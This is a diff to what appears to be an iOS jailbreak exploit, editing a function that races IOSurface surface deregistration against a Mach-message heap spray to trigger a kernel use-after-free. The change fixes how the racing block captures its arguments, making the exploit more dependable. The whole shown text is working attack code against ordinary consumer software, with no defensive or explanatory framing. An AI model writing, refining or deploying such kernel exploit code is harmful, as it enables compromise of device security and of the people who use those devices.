@@ -49204,6 +49204,7 @@ void iosurface_concurrent_uaf_race(ISRLogBlock log, ISRDoneBlock done) {
         // MM2: Concurrent race — 10 rounds
         log(@"JB75: --- MM2: Concurrent deregister+spray race (10 rounds) ---");
 
+        unsigned int *spray_ports_ptr = spray_ports;
         for (int round = 0; round < 10 && !isr_stopped(); round++) {
             uint64_t regIn[3] = {surfID, 0xCC75000000000000ULL | (uint64_t)round, 0};
             int rReg = jb41_callSel(conn, 17, regIn, 24, 1, wp, sym_call, sym_async);
@@ -49213,13 +49214,15 @@ void iosurface_concurrent_uaf_race(ISRLogBlock log, ISRDoneBlock done) {
                 continue;
             }
 
+            uint64_t dereg0 = regIn[0], dereg1 = regIn[1], dereg2 = regIn[2];
             __block volatile int deregDone = 0;
             dispatch_semaphore_t startGun = dispatch_semaphore_create(0);
             dispatch_queue_t raceQ = dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_HIGH, 0);
 
             dispatch_async(raceQ, ^{
                 dispatch_semaphore_wait(startGun, DISPATCH_TIME_FOREVER);
-                jb41_callSel(conn, 18, regIn, 24, 0, wp, sym_call, sym_async);
+                uint64_t din[3] = {dereg0, dereg1, dereg2};
+                jb41_callSel(conn, 18, din, 24, 0, wp, sym_call, sym_async);
                 atomic_store((volatile _Atomic int *)&deregDone, 1);
             });
 
@@ -49234,7 +49237,7 @@ void iosurface_concurrent_uaf_race(ISRLogBlock log, ISRDoneBlock done) {
                         memset(&msg, 0, sizeof(msg));
                         msg.hdr.msgh_bits = MACH_MSGH_BITS_SET(MACH_MSG_TYPE_COPY_SEND, 0, 0, 0);
                         msg.hdr.msgh_size = sizeof(msg);
-                        msg.hdr.msgh_remote_port = spray_ports[s];
+                        msg.hdr.msgh_remote_port = spray_ports_ptr[s];
                         msg.hdr.msgh_local_port = MACH_PORT_NULL;
                         msg.hdr.msgh_id = 0x75000000 | (round << 16) | (s << 8) | m;
                         msg.pad[0] = 0xCC;
